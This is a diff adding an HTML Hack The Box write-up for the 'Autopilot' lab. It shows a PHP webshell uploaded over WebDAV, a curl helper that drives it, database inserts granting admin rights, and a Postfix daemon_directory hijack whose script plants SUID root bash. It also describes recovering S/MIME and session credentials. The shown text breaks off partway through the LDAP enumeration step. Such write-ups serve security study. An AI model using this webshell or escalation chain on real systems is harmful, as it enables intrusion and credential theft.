@@ -1,0 +1,977 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>HTB — Autopilot — Charnyl Adaro</title>
+    <meta name="description" content="Hack The Box Autopilot writeup by Charnyl Adaro — Insane, Windows / AD. Sanitized full-box walkthrough." />
+    <meta property="og:type" content="article" />
+    <meta property="og:title" content="HTB — Autopilot — HTB Writeup" />
+    <meta property="og:description" content="Autopilot — Insane Windows / AD. Full sanitized walkthrough." />
+    <meta property="og:url" content="https://charnyladaro.github.io/portfolio/writeups/autopilot.html" />
+    <meta property="og:image" content="https://charnyladaro.github.io/portfolio/assets/profile-pic.png" />
+    <link rel="icon" type="image/png" href="../assets/cha-logo.png" />
+    <link rel="stylesheet" href="../style.css" />
+    <link rel="stylesheet" href="../assets/pygments.css" />
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css" />
+</head>
+<body>
+    <a href="#main" class="skip-link">Skip to content</a>
+
+    <nav class="navbar" aria-label="Main navigation">
+        <div class="container nav-inner">
+            <a href="../index.html" class="logo" aria-label="Charnyl Adaro — home">
+                <span class="logo-mark">&gt;_</span>
+                <span class="logo-name">charnyl<span class="logo-dim">.adaro</span></span>
+            </a>
+            <ul class="nav-links" id="navLinks">
+                <li><a href="../index.html#about" class="nav-link">about</a></li>
+                <li><a href="../index.html#skills" class="nav-link">skills</a></li>
+                <li><a href="../index.html#experience" class="nav-link">experience</a></li>
+                <li><a href="../writeups.html" class="nav-link active">writeups</a></li>
+                <li><a href="../index.html#certifications" class="nav-link">certs</a></li>
+                <li><a href="../index.html#contact" class="nav-link">contact</a></li>
+                <li><a href="../index.html#contact" class="nav-cta">hire me</a></li>
+            </ul>
+            <button class="hamburger" id="hamburger" type="button" aria-label="Toggle navigation menu" aria-expanded="false" aria-controls="navLinks">
+                <span></span>
+                <span></span>
+                <span></span>
+            </button>
+        </div>
+    </nav>
+
+    <main id="main">
+        <header class="writeup-hero">
+            <div class="container">
+                <div class="breadcrumb">
+                    <a href="../index.html">~</a><span>/</span><a href="../writeups.html">writeups</a><span>/</span>autopilot
+                </div>
+                <div class="writeup-meta">
+                    <span class="badge badge--insane">Insane</span>
+                    <span class="badge badge--os">Windows / AD</span>
+                    <span class="badge">Season 12</span>
+                    <span class="sep">·</span>
+                    <span class="meta-item"><i class="far fa-calendar"></i> 23 Oct 2026</span>
+                    <span class="sep">·</span>
+                    <span class="meta-item"><i class="fas fa-flag-checkered"></i> user + root</span>
+                </div>
+                <h1>HTB — Autopilot</h1>
+                <div class="wc-tags"><span class="tag">grommunio</span><span class="tag">Postfix hijack</span><span class="tag">S/MIME</span><span class="tag">ADCS</span><span class="tag">token theft</span></div>
+
+                <div class="chain-box">
+                    <div class="chain-label">attack chain</div>
+                    <p>grommunio webmail → PHP execution in user-writable Files storage → Postfix daemon_directory hijack to root → S/MIME and session credential harvest → Domain Admin token impersonation → DCSync.</p>
+                </div>
+
+                <div class="notice">
+                    <i class="fas fa-triangle-exclamation"></i>
+                    <div>
+                        <strong>Sanitized + spoiler warning.</strong>
+                        Every flag, password, hash, token, and key in this writeup has been redacted.
+                        These machines may still be active on Hack The Box — if you are currently
+                        working on one, close this page and come back after you've owned it.
+                    </div>
+                </div>
+            </div>
+        </header>
+
+        <div class="container writeup-layout">
+            <aside class="writeup-aside">
+                <div class="toc-sticky">
+                    <details class="toc-box" open>
+                        <summary>// on_this_page</summary>
+                        <div class="toc">
+<ul>
+<li><a href="#flags">Flags</a></li>
+<li><a href="#executive-summary">Executive summary</a></li>
+<li><a href="#1-environment">1. Environment</a><ul>
+<li><a href="#starting-credentials">Starting credentials</a></li>
+</ul>
+</li>
+<li><a href="#2-initial-access-grommunio-webmail">2. Initial access — grommunio webmail</a><ul>
+<li><a href="#21-web-login">2.1 Web login</a></li>
+<li><a href="#22-mailbox-enumeration-over-ews">2.2 Mailbox enumeration over EWS</a></li>
+<li><a href="#23-php-execution-in-the-files-data-directory">2.3 PHP execution in the Files data directory</a></li>
+<li><a href="#24-command-execution-as-grofiles">2.4 Command execution as grofiles</a></li>
+</ul>
+</li>
+<li><a href="#3-privilege-escalation-postfix-daemon_directory-hijack">3. Privilege escalation — Postfix daemon_directory hijack</a><ul>
+<li><a href="#31-database-access-and-temporary-admin-role">3.1 Database access and temporary admin role</a></li>
+<li><a href="#32-admin-api-login">3.2 Admin API login</a></li>
+<li><a href="#33-the-dbconf-commit-hook">3.3 The dbconf commit hook</a></li>
+<li><a href="#34-delivering-the-payload">3.4 Delivering the payload</a></li>
+<li><a href="#35-suid-root-bash-and-the-user-flag">3.5 SUID root bash and the user flag</a></li>
+</ul>
+</li>
+<li><a href="#4-credential-harvesting-from-grommunio">4. Credential harvesting from grommunio</a><ul>
+<li><a href="#41-database-and-service-accounts">4.1 Database and service accounts</a></li>
+<li><a href="#42-smime-mail">4.2 S/MIME mail</a></li>
+<li><a href="#43-grommunio-web-session-store">4.3 grommunio web session store</a></li>
+<li><a href="#44-recovered-credential-set">4.4 Recovered credential set</a></li>
+</ul>
+</li>
+<li><a href="#5-ad-enumeration-and-pivot">5. AD enumeration and pivot</a><ul>
+<li><a href="#51-ldap-enumeration-with-svc_ldap">5.1 LDAP enumeration with svc_ldap</a></li>
+<li><a href="#52-adcs-enumeration">5.2 ADCS enumeration</a></li>
+<li><a href="#53-reverse-socks-tunnel-with-chisel">5.3 Reverse SOCKS tunnel with chisel</a></li>
+<li><a href="#54-socksconnectso-transparent-socks-for-impacket">5.4 socksconnect.so — transparent SOCKS for Impacket</a></li>
+</ul>
+</li>
+<li><a href="#6-ws02-system-and-domain-admin-token">6. WS02 — SYSTEM and Domain Admin token</a><ul>
+<li><a href="#61-system-via-atexec">6.1 SYSTEM via atexec</a></li>
+<li><a href="#62-finding-the-domain-admin-token">6.2 Finding the Domain Admin token</a></li>
+<li><a href="#63-in-process-token-impersonation">6.3 In-process token impersonation</a></li>
+<li><a href="#64-root-flag">6.4 Root flag</a></li>
+</ul>
+</li>
+<li><a href="#7-cleanup">7. Cleanup</a><ul>
+<li><a href="#71-restoring-postfix">7.1 Restoring Postfix</a></li>
+<li><a href="#72-removing-the-temporary-admin-role">7.2 Removing the temporary admin role</a></li>
+<li><a href="#73-removing-web-artifacts">7.3 Removing web artifacts</a></li>
+<li><a href="#74-clearing-the-dns-plugin-value">7.4 Clearing the DNS plugin value</a></li>
+<li><a href="#75-shutting-down-the-tunnels">7.5 Shutting down the tunnels</a></li>
+</ul>
+</li>
+<li><a href="#8-root-causes-and-takeaways">8. Root causes and takeaways</a></li>
+<li><a href="#appendix-a-key-commands">Appendix A — Key commands</a></li>
+<li><a href="#appendix-b-recovered-credentials">Appendix B — Recovered credentials</a></li>
+<li><a href="#appendix-c-artifacts-used">Appendix C — Artifacts used</a></li>
+</ul>
+</div>
+
+                    </details>
+                    <p class="aside-note">
+                        source: Hack The Box lab · authorized testing only<br />
+                        flags + credentials redacted
+                    </p>
+                </div>
+            </aside>
+
+            <article class="prose">
+                <p><strong>Lab:</strong> Hack The Box — Autopilot<br />
+<strong>Date:</strong> 23 October 2026<br />
+<strong>Target:</strong> <code>10.129.3.216</code> / <code>grommunio.autopilot.htb</code><br />
+<strong>Scope:</strong> Authorized HTB lab environment.</p>
+<hr />
+<h2 id="flags">Flags</h2>
+<table>
+<thead>
+<tr>
+<th>Flag</th>
+<th>Value</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>User</strong></td>
+<td><code>HTB{user_flag_redacted}</code></td>
+</tr>
+<tr>
+<td><strong>Root</strong></td>
+<td><code>HTB{root_flag_redacted}</code></td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2 id="executive-summary">Executive summary</h2>
+<p>Autopilot exposed a grommunio mail/files server. The starting credentials for
+<code>deborah.hernandez</code> gave access to the webmail and Files application. The Files
+data directory was both user-writable and PHP-executable, which produced command
+execution as the <code>grofiles</code> service account. From there I recovered the
+grommunio database credentials, added a temporary admin role, and abused the
+grommunio admin API's <code>dbconf</code> commit hook to redirect Postfix's
+<code>daemon_directory</code> to a user-controlled script. Postfix reloaded as root and
+executed the script, giving a SUID root bash and the user flag.</p>
+<p>With root on grommunio I recovered service-account passwords, decrypted S/MIME
+mail and grommunio web sessions, and obtained credentials for the AD environment.
+A reverse SOCKS tunnel through grommunio provided access to DC01 and WS02.
+<code>stephanie.lewis</code> was a local administrator on WS02; <code>atexec.py</code> gave SYSTEM.
+A Domain Admin token (<code>da-stephanie.lewis</code>) was present in an interactive
+PowerShell process on WS02. I duplicated that token in-process, impersonated it,
+and read the Administrator desktop on DC01 for the root flag.</p>
+<p>The final step was cleanup: restoring Postfix, removing the temporary admin role
+and web artifacts, clearing a DNS <code>ServerLevelPluginDll</code> value that had been set
+during an attempted side path, and shutting down the tunnels.</p>
+<hr />
+<h2 id="1-environment">1. Environment</h2>
+<table>
+<thead>
+<tr>
+<th>Host</th>
+<th>Address</th>
+<th>Role</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>External target</td>
+<td><code>10.129.3.216</code></td>
+<td>grommunio web/mail front end</td>
+</tr>
+<tr>
+<td>grommunio</td>
+<td><code>172.16.20.10</code></td>
+<td>Internal mail/files server</td>
+</tr>
+<tr>
+<td>DC01</td>
+<td><code>172.16.20.1</code></td>
+<td>Domain controller</td>
+</tr>
+<tr>
+<td>WS02</td>
+<td><code>172.16.20.15</code></td>
+<td>Workstation / jump host</td>
+</tr>
+<tr>
+<td>Attacker</td>
+<td><code>10.10.14.1</code></td>
+<td>HTB VPN address</td>
+</tr>
+</tbody>
+</table>
+<p>Domain: <code>autopilot.htb</code><br />
+Base DN: <code>DC=autopilot,DC=htb</code></p>
+<h3 id="starting-credentials">Starting credentials</h3>
+<table>
+<thead>
+<tr>
+<th>Account</th>
+<th>Password</th>
+<th>Notes</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>deborah.hernandez</code></td>
+<td><code>[REDACTED]</code></td>
+<td>Initial webmail/Files access</td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2 id="2-initial-access-grommunio-webmail">2. Initial access — grommunio webmail</h2>
+<h3 id="21-web-login">2.1 Web login</h3>
+<p>I logged in to the grommunio web interface with the starting credentials:</p>
+<div class="highlight"><pre><span></span><code>https://grommunio.autopilot.htb/web/
+</code></pre></div>
+
+<p>The successful login returned a <code>303</code> redirect to <code>/web/</code> and set the
+grommunio session cookies:</p>
+<div class="highlight"><pre><span></span><code><span class="kr">HTTP</span><span class="o">/</span><span class="m">2</span> <span class="m">303</span>
+<span class="na">set-cookie</span><span class="o">:</span> <span class="l">__Secure-encryption-store-key=[COOKIE_REDACTED]; path=/; secure; HttpOnly; SameSite=None</span>
+<span class="na">set-cookie</span><span class="o">:</span> <span class="l">webapp_title=deborah.hernandez; path=/; secure; HttpOnly; SameSite=Lax</span>
+<span class="na">set-cookie</span><span class="o">:</span> <span class="l">__Secure-GROMMUNIO_WEB=[COOKIE_REDACTED]; path=/; secure; HttpOnly; SameSite=None</span>
+<span class="na">location</span><span class="o">:</span> <span class="l">/web/</span>
+</code></pre></div>
+
+<p>The <code>__Secure-encryption-store-key</code> cookie later became useful: grommunio uses
+it to encrypt saved values in the server-side PHP session store.</p>
+<h3 id="22-mailbox-enumeration-over-ews">2.2 Mailbox enumeration over EWS</h3>
+<p>The mailbox was reachable through the Exchange Web Services endpoint:</p>
+<div class="highlight"><pre><span></span><code>https://grommunio.autopilot.htb/EWS/Exchange.asmx
+</code></pre></div>
+
+<p>Using Deborah's credentials with Basic auth, I enumerated folders and mail
+items with <code>FindItem</code>/<code>GetItem</code> requests. The mailbox contained an S/MIME
+encrypted message from Stephanie Lewis to Joshua Harris with the subject
+<strong>"Re: Congratulations on the promotion!"</strong>. That message later yielded the
+<code>sa-joshua.harris</code> credentials.</p>
+<p>The EWS requests were scripted with Python; the relevant helper was
+<code>ews_dump.py</code>, which walked the mailbox and saved the message metadata.</p>
+<h3 id="23-php-execution-in-the-files-data-directory">2.3 PHP execution in the Files data directory</h3>
+<p>The Files application stores user data under:</p>
+<div class="highlight"><pre><span></span><code>/var/lib/grommunio-files/data/&lt;user&gt;/
+</code></pre></div>
+
+<p>That directory is writable through the Files WebDAV endpoint and is also served
+under the web root as:</p>
+<div class="highlight"><pre><span></span><code>https://grommunio.autopilot.htb/files/data/&lt;user&gt;/...
+</code></pre></div>
+
+<p>Because PHP files in that path are executed by the web server, a file upload is
+also code execution. I first uploaded a harmless proof-of-execution file:</p>
+<div class="highlight"><pre><span></span><code><span class="cp">&lt;?php</span> <span class="k">echo</span> <span class="s2">&quot;PWNED_&quot;</span><span class="o">.</span><span class="nb">php_uname</span><span class="p">();</span> <span class="cp">?&gt;</span>
+</code></pre></div>
+
+<p>and confirmed it executed. I then uploaded the actual command shell:</p>
+<div class="highlight"><pre><span></span><code><span class="cp">&lt;?php</span> <span class="k">if</span><span class="p">(</span><span class="nb">isset</span><span class="p">(</span><span class="nv">$_REQUEST</span><span class="p">[</span><span class="s2">&quot;c&quot;</span><span class="p">])){</span><span class="k">echo</span> <span class="nb">shell_exec</span><span class="p">(</span><span class="nv">$_REQUEST</span><span class="p">[</span><span class="s2">&quot;c&quot;</span><span class="p">]);}</span> <span class="cp">?&gt;</span>
+</code></pre></div>
+
+<p>WebDAV upload:</p>
+<div class="highlight"><pre><span></span><code>curl<span class="w"> </span>-k<span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>--resolve<span class="w"> </span>grommunio.autopilot.htb:443:10.129.3.216<span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-u<span class="w"> </span><span class="s1">&#39;deborah.hernandez:[REDACTED]&#39;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-T<span class="w"> </span>cmd.php<span class="w"> </span><span class="se">\</span>
+<span class="w">  </span><span class="s1">&#39;https://grommunio.autopilot.htb/files/remote.php/dav/files/deborah.hernandez/cmd.php&#39;</span>
+</code></pre></div>
+
+<p>Execution URL:</p>
+<div class="highlight"><pre><span></span><code>https://grommunio.autopilot.htb/files/data/deborah.hernandez/files/cmd.php
+</code></pre></div>
+
+<h3 id="24-command-execution-as-grofiles">2.4 Command execution as <code>grofiles</code></h3>
+<p>A small helper (<code>rce.sh</code>) sent commands to the shell:</p>
+<div class="highlight"><pre><span></span><code><span class="ch">#!/bin/bash</span>
+<span class="c1"># usage: ./rce.sh &#39;command&#39;</span>
+curl<span class="w"> </span>-k<span class="w"> </span>-s<span class="w"> </span>--max-time<span class="w"> </span><span class="m">90</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>--resolve<span class="w"> </span>grommunio.autopilot.htb:443:10.129.3.216<span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>--data-urlencode<span class="w"> </span><span class="s2">&quot;c=</span><span class="nv">$*</span><span class="s2">&quot;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span><span class="s2">&quot;https://grommunio.autopilot.htb/files/data/deborah.hernandez/files/cmd.php&quot;</span>
+</code></pre></div>
+
+<p>Example:</p>
+<div class="highlight"><pre><span></span><code>./rce.sh<span class="w"> </span><span class="s1">&#39;id; hostname; uname -a&#39;</span>
+</code></pre></div>
+
+<p>Output:</p>
+<div class="highlight"><pre><span></span><code>uid=462(grofiles) gid=462(grofiles) groups=462(grofiles)
+grommunio
+Linux ...
+</code></pre></div>
+
+<p>This was arbitrary command execution as the unprivileged <code>grofiles</code> account.</p>
+<hr />
+<h2 id="3-privilege-escalation-postfix-daemon_directory-hijack">3. Privilege escalation — Postfix <code>daemon_directory</code> hijack</h2>
+<h3 id="31-database-access-and-temporary-admin-role">3.1 Database access and temporary admin role</h3>
+<p>The grommunio database was reachable locally with the application credentials:</p>
+<div class="highlight"><pre><span></span><code>mysql<span class="w"> </span>-h127.0.0.1<span class="w"> </span>-ugrommunio<span class="w"> </span>-p<span class="s1">&#39;[REDACTED]&#39;</span><span class="w"> </span>grommunio
+</code></pre></div>
+
+<p>Deborah's user id was <code>7</code>. To use the administrative API, I added a temporary
+role with the <code>SystemAdmin</code> permission and linked it to her account. The
+effective statements against the grommunio schema were:</p>
+<div class="highlight"><pre><span></span><code><span class="k">INSERT</span><span class="w"> </span><span class="k">INTO</span><span class="w"> </span><span class="n">admin_roles</span><span class="w"> </span><span class="p">(</span><span class="n">id</span><span class="p">,</span><span class="w"> </span><span class="n">name</span><span class="p">,</span><span class="w"> </span><span class="n">description</span><span class="p">)</span>
+<span class="k">VALUES</span><span class="w"> </span><span class="p">(</span><span class="mi">1</span><span class="p">,</span><span class="w"> </span><span class="s1">&#39;ctfadmin&#39;</span><span class="p">,</span><span class="w"> </span><span class="s1">&#39;CTF temporary admin&#39;</span><span class="p">);</span>
+
+<span class="k">INSERT</span><span class="w"> </span><span class="k">INTO</span><span class="w"> </span><span class="n">admin_role_permission_relation</span><span class="w"> </span><span class="p">(</span><span class="n">role_id</span><span class="p">,</span><span class="w"> </span><span class="n">permission</span><span class="p">)</span>
+<span class="k">VALUES</span><span class="w"> </span><span class="p">(</span><span class="mi">1</span><span class="p">,</span><span class="w"> </span><span class="s1">&#39;SystemAdmin&#39;</span><span class="p">);</span>
+
+<span class="k">INSERT</span><span class="w"> </span><span class="k">INTO</span><span class="w"> </span><span class="n">admin_user_role_relation</span><span class="w"> </span><span class="p">(</span><span class="n">user_id</span><span class="p">,</span><span class="w"> </span><span class="n">role_id</span><span class="p">)</span>
+<span class="k">VALUES</span><span class="w"> </span><span class="p">(</span><span class="mi">7</span><span class="p">,</span><span class="w"> </span><span class="mi">1</span><span class="p">);</span>
+</code></pre></div>
+
+<blockquote>
+<p>The role and relations were removed during cleanup.</p>
+</blockquote>
+<h3 id="32-admin-api-login">3.2 Admin API login</h3>
+<p>The grommunio admin API listens only on loopback:</p>
+<div class="highlight"><pre><span></span><code>https://127.0.0.1:8443/api/v1
+</code></pre></div>
+
+<p>Login with Deborah's credentials:</p>
+<div class="highlight"><pre><span></span><code><span class="nv">API</span><span class="o">=</span>https://127.0.0.1:8443/api/v1
+curl<span class="w"> </span>-sk<span class="w"> </span>-o<span class="w"> </span>/tmp/alogin.json<span class="w"> </span><span class="s2">&quot;</span><span class="nv">$API</span><span class="s2">/login&quot;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>--data-urlencode<span class="w"> </span><span class="s1">&#39;user=deborah.hernandez@autopilot.htb&#39;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>--data-urlencode<span class="w"> </span><span class="s1">&#39;pass=[REDACTED]&#39;</span>
+</code></pre></div>
+
+<p>The response contained a JWT and CSRF token:</p>
+<div class="highlight"><pre><span></span><code><span class="p">{</span>
+<span class="w">  </span><span class="nt">&quot;grommunioAuthJwt&quot;</span><span class="p">:</span><span class="w"> </span><span class="s2">&quot;...&quot;</span><span class="p">,</span>
+<span class="w">  </span><span class="nt">&quot;csrf&quot;</span><span class="p">:</span><span class="w"> </span><span class="s2">&quot;...&quot;</span>
+<span class="p">}</span>
+</code></pre></div>
+
+<p>These were sent as:</p>
+<div class="highlight"><pre><span></span><code>Cookie: grommunioAuthJwt=&lt;jwt&gt;
+X-Csrf-Token: &lt;csrf&gt;
+</code></pre></div>
+
+<h3 id="33-the-dbconf-commit-hook">3.3 The <code>dbconf</code> commit hook</h3>
+<p>grommunio's <code>system/dbconf</code> API manages service configuration files. For
+Postfix, the <code>grommunio-dbconf</code> service had a <code>commit_file</code> hook equivalent to:</p>
+<div class="highlight"><pre><span></span><code>sudo postconf -e $FILE_S &amp;&amp; systemctl reload postfix
+</code></pre></div>
+
+<p>That hook runs with elevated privileges. A <code>PUT</code> to the Postfix <code>main</code> config
+therefore both writes <code>main.cf</code> and reloads Postfix.</p>
+<p>The key configuration item is <code>daemon_directory</code>. On reload, Postfix executes
+the <code>postfix-script</code> wrapper from that directory <strong>as root</strong>. If
+<code>daemon_directory</code> points at a directory writable by <code>grofiles</code>, the wrapper is
+attacker-controlled.</p>
+<h3 id="34-delivering-the-payload">3.4 Delivering the payload</h3>
+<p>I created a <code>pwn</code> directory in Deborah's Files area and uploaded a malicious
+<code>postfix-script</code> through WebDAV:</p>
+<div class="highlight"><pre><span></span><code><span class="nv">D</span><span class="o">=</span>/var/lib/grommunio-files/data/deborah.hernandez/files/pwn
+</code></pre></div>
+
+<p>Payload (simplified):</p>
+<div class="highlight"><pre><span></span><code><span class="ch">#!/bin/sh</span>
+<span class="c1"># Runs as root when Postfix reloads.</span>
+cp<span class="w"> </span>/root/user.txt<span class="w"> </span>/tmp/user.txt<span class="w"> </span><span class="m">2</span>&gt;/dev/null
+chmod<span class="w"> </span><span class="m">644</span><span class="w"> </span>/tmp/user.txt<span class="w"> </span><span class="m">2</span>&gt;/dev/null
+
+<span class="k">for</span><span class="w"> </span>d<span class="w"> </span><span class="k">in</span><span class="w"> </span>/tmp<span class="w"> </span>/var/tmp<span class="w"> </span>/dev/shm<span class="p">;</span><span class="w"> </span><span class="k">do</span>
+<span class="w">  </span>cp<span class="w"> </span>/usr/bin/bash<span class="w"> </span><span class="s2">&quot;</span><span class="nv">$d</span><span class="s2">/rootbash&quot;</span><span class="w"> </span><span class="m">2</span>&gt;/dev/null
+<span class="w">  </span>chmod<span class="w"> </span><span class="m">4755</span><span class="w"> </span><span class="s2">&quot;</span><span class="nv">$d</span><span class="s2">/rootbash&quot;</span><span class="w"> </span><span class="m">2</span>&gt;/dev/null
+<span class="k">done</span>
+<span class="nb">exit</span><span class="w"> </span><span class="m">0</span>
+</code></pre></div>
+
+<p>The script was made executable through the <code>grofiles</code> shell:</p>
+<div class="highlight"><pre><span></span><code>./rce.sh<span class="w"> </span><span class="s1">&#39;chmod 755 /var/lib/grommunio-files/data/deborah.hernandez/files/pwn/postfix-script&#39;</span>
+</code></pre></div>
+
+<p>Then I pointed <code>daemon_directory</code> at the <code>pwn</code> directory through the admin API:</p>
+<div class="highlight"><pre><span></span><code>curl<span class="w"> </span>-sk<span class="w"> </span>-X<span class="w"> </span>PUT<span class="w"> </span><span class="s2">&quot;</span><span class="nv">$API</span><span class="s2">/system/dbconf/postfix/main/&quot;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-H<span class="w"> </span><span class="s2">&quot;Cookie: grommunioAuthJwt=</span><span class="nv">$JWT</span><span class="s2">&quot;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-H<span class="w"> </span><span class="s2">&quot;X-Csrf-Token: </span><span class="nv">$CSRF</span><span class="s2">&quot;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-H<span class="w"> </span><span class="s1">&#39;Content-Type: application/json&#39;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-d<span class="w"> </span><span class="s1">&#39;{&quot;data&quot;:{&quot;daemon_directory&quot;:&quot;/var/lib/grommunio-files/data/deborah.hernandez/files/pwn&quot;}}&#39;</span>
+</code></pre></div>
+
+<p>The API applied the change and ran:</p>
+<div class="highlight"><pre><span></span><code>postconf -e daemon_directory=/var/lib/grommunio-files/data/deborah.hernandez/files/pwn
+systemctl reload postfix
+</code></pre></div>
+
+<p>Postfix reloaded and executed the uploaded <code>postfix-script</code> as root.</p>
+<h3 id="35-suid-root-bash-and-the-user-flag">3.5 SUID root bash and the user flag</h3>
+<p>The payload created a SUID copy of bash. The first copy was in <code>/tmp</code>; a later
+re-stage placed one in the web-accessible <code>pwn</code> directory so it could be used
+through the webshell:</p>
+<div class="highlight"><pre><span></span><code>/var/lib/grommunio-files/data/deborah.hernandez/files/pwn/rootbash
+</code></pre></div>
+
+<p>Check:</p>
+<div class="highlight"><pre><span></span><code>./rce.sh<span class="w"> </span><span class="s1">&#39;/var/lib/grommunio-files/data/deborah.hernandez/files/pwn/rootbash -p -c &quot;id&quot;&#39;</span>
+</code></pre></div>
+
+<p>Output:</p>
+<div class="highlight"><pre><span></span><code>uid=462(grofiles) gid=462(grofiles) euid=0(root) groups=462(grofiles)
+</code></pre></div>
+
+<p>The payload had copied <code>/root/user.txt</code> to <code>/tmp/user.txt</code>. Reading it gave the
+user flag:</p>
+<div class="highlight"><pre><span></span><code>./rce.sh<span class="w"> </span><span class="s1">&#39;cat /tmp/user.txt&#39;</span>
+</code></pre></div>
+
+<div class="highlight"><pre><span></span><code>HTB{user_flag_redacted}
+</code></pre></div>
+
+<p>At this point grommunio was fully compromised as root.</p>
+<hr />
+<h2 id="4-credential-harvesting-from-grommunio">4. Credential harvesting from grommunio</h2>
+<h3 id="41-database-and-service-accounts">4.1 Database and service accounts</h3>
+<p>With root on grommunio I read the application configuration and database. The
+following secrets were recovered:</p>
+<table>
+<thead>
+<tr>
+<th>Secret</th>
+<th>Value</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>MySQL <code>grommunio</code> user</td>
+<td><code>[REDACTED]</code></td>
+</tr>
+<tr>
+<td><code>svc_ldap</code></td>
+<td><code>[REDACTED]</code></td>
+</tr>
+<tr>
+<td><code>svc_smime</code></td>
+<td><code>[REDACTED]</code></td>
+</tr>
+<tr>
+<td>S/MIME passphrase</td>
+<td><code>[REDACTED]</code></td>
+</tr>
+</tbody>
+</table>
+<p><code>svc_ldap</code> had LDAP read access to the domain. <code>svc_smime</code> was the S/MIME
+service account used by the mail stack.</p>
+<h3 id="42-smime-mail">4.2 S/MIME mail</h3>
+<p>The mailbox data lives under:</p>
+<div class="highlight"><pre><span></span><code>/var/lib/gromox/user/autopilot.htb/&lt;user&gt;/eml/
+</code></pre></div>
+
+<p>I enumerated the messages with <code>find</code> and a small Python parser:</p>
+<div class="highlight"><pre><span></span><code>find<span class="w"> </span>/var/lib/gromox/user/autopilot.htb<span class="w"> </span>-path<span class="w"> </span><span class="s1">&#39;*/eml/*&#39;</span><span class="w"> </span>-type<span class="w"> </span>f<span class="w"> </span>-print
+</code></pre></div>
+
+<p>The interesting message was an S/MIME encrypted mail from
+<code>stephanie.lewis@autopilot.htb</code> to <code>joshua.harris@autopilot.htb</code>:</p>
+<div class="highlight"><pre><span></span><code>Subject: Re: Congratulations on the promotion!
+</code></pre></div>
+
+<p>The grommunio S/MIME plugin stores per-user PKCS#12 material. I located the
+relevant blobs with <code>findp12.py</code>/<code>getp12.py</code>; some were Zstandard-compressed
+(the blobs begin with the magic bytes <code>28 b5 2f fd</code>). After extracting the
+recipient certificate and private key, I decrypted the message using the S/MIME
+passphrase.</p>
+<p>The decrypted body contained:</p>
+<div class="highlight"><pre><span></span><code>User: sa-joshua.harris
+
+Pass: [REDACTED]
+</code></pre></div>
+
+<p>This account was the service administrator for Joshua Harris.</p>
+<h3 id="43-grommunio-web-session-store">4.3 grommunio web session store</h3>
+<p>grommunio stores web sessions under:</p>
+<div class="highlight"><pre><span></span><code>/var/lib/grommunio-web/session/sess_*
+</code></pre></div>
+
+<p>The session payload is PHP-serialized data with an <code>encryption-store</code> section.
+Each value is encrypted, and the session record includes:</p>
+<ul>
+<li>the encrypted <code>username</code></li>
+<li>the encrypted <code>password</code></li>
+<li>the encrypted <code>smime</code> passphrase</li>
+<li>the encryption IV</li>
+<li>a frontend fingerprint</li>
+</ul>
+<p>The <code>__Secure-encryption-store-key</code> cookie set at login is the key material for
+the store. The session class (<code>class.encryptionstore.php</code>) shows how the values
+are encrypted and decrypted.</p>
+<p>Using the session files and the encryption-store key, I recovered the saved
+credentials:</p>
+<table>
+<thead>
+<tr>
+<th>Account</th>
+<th>Password</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>stephanie.lewis</code></td>
+<td><code>[REDACTED]</code></td>
+</tr>
+<tr>
+<td><code>joshua.harris</code></td>
+<td><code>[REDACTED]</code></td>
+</tr>
+<tr>
+<td><code>deborah.hernandez</code></td>
+<td><code>[REDACTED]</code></td>
+</tr>
+<tr>
+<td>S/MIME passphrase</td>
+<td><code>[REDACTED]</code></td>
+</tr>
+</tbody>
+</table>
+<h3 id="44-recovered-credential-set">4.4 Recovered credential set</h3>
+<table>
+<thead>
+<tr>
+<th>Account</th>
+<th>Secret</th>
+<th>Access</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>deborah.hernandez</code></td>
+<td><code>[REDACTED]</code></td>
+<td>Webmail/Files</td>
+</tr>
+<tr>
+<td><code>svc_ldap</code></td>
+<td><code>[REDACTED]</code></td>
+<td>LDAP/LDAPS</td>
+</tr>
+<tr>
+<td><code>svc_smime</code></td>
+<td><code>[REDACTED]</code></td>
+<td>S/MIME service</td>
+</tr>
+<tr>
+<td><code>stephanie.lewis</code></td>
+<td><code>[REDACTED]</code></td>
+<td>WS02 local administrator</td>
+</tr>
+<tr>
+<td><code>joshua.harris</code></td>
+<td><code>[REDACTED]</code></td>
+<td>User mailbox</td>
+</tr>
+<tr>
+<td><code>sa-joshua.harris</code></td>
+<td><code>[REDACTED]</code></td>
+<td>System Administrators, DnsAdmins</td>
+</tr>
+<tr>
+<td>MySQL <code>grommunio</code></td>
+<td><code>[REDACTED]</code></td>
+<td>grommunio DB</td>
+</tr>
+<tr>
+<td>S/MIME passphrase</td>
+<td><code>[REDACTED]</code></td>
+<td>S/MIME key store</td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2 id="5-ad-enumeration-and-pivot">5. AD enumeration and pivot</h2>
+<h3 id="51-ldap-enumeration-with-svc_ldap">5.1 LDAP enumeration with <code>svc_ldap</code></h3>
+<p>The domain controller was reachable over LDAPS:</p>
+<div class="highlight"><pre><span></span><code>ldapsearch<span class="w"> </span>-x<span class="w"> </span>-H<span class="w"> </span>ldaps://172.16.20.1:636<span class="w"> </span><span class="se">\</span>
